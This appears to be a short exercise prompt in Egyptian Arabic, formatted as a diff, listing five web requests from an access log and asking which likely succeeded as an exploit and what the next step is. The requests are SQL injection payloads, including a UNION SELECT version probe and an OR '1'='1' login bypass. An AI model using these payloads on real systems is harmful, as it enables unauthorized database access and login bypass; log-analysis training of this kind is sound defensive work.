@@ -1,0 +1,7 @@
+من access.log:
+1) /products?id=5
+2) /products?id=5%27
+3) /products?id=5%20UNION%20SELECT%20null,version()--
+4) /products?id=5%20AND%201=1
+5) /login?user=admin%27%20OR%20%271%27%3D%271%27--
+رتّب وحدد أنهي استغلال ناجح محتمل وإيه خطوتك.
